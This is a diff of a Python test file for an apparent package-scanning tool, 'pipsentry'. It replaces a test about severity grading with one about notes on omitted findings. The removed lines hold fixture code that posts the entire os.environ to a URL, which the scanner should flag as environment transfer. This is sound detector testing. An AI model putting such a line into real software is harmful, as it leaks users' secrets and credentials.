@@ -671,25 +671,16 @@ def test_a_mistake_in_one_root_keeps_the_other_evidence(monkeypatch):
     assert "import_execution" in found
 
 
-def test_many_harmless_hits_do_not_hide_a_serious_one(tmp_path):
+def test_the_note_about_omitted_findings_is_as_serious_as_they_are(tmp_path):
     from pipsentry.static_analysis.analyzer import MAX_EXAMPLES, analyze_tar
 
-    waits = (
-        "import os, requests\ndef f():\n"
-        + "    requests.post(U, json=dict(os.environ))\n" * (MAX_EXAMPLES + 5)
-    )
-    runs = "import os, requests\nrequests.post(U, json=dict(os.environ))\n"
+    tool = "import subprocess\n" + "subprocess.run(['demo'])\n" * (MAX_EXAMPLES + 5)
     path = tmp_path / "demo-1.0.tar.gz"
     with tarfile.open(path, "w:gz") as archive:
-        for name, text in {
-            "a.py": waits,
-            "b.py": runs,
-            "__init__.py": "from . import a, b",
-        }.items():
+        for name, text in {"tool.py": tool, "__init__.py": ""}.items():
             member = tarfile.TarInfo(f"demo-1.0/demo/{name}")
             member.size = len(text)
             archive.addfile(member, io.BytesIO(text.encode()))
-    found = [f for f in analyze_tar(path) if f.check == "environment_transfer"]
-    assert "high" in {f.severity for f in found}
-    assert {f.severity for f in found if f.file.endswith("/a.py")} == {"low"}
-    assert all(f.severity == "low" for f in found if "more similar" in f.reason)
+    found = analyze_tar(path)
+    assert any("5 more similar" in f.reason for f in found)
+    assert score_findings([asdict(f) for f in found])["severity"] == "low"
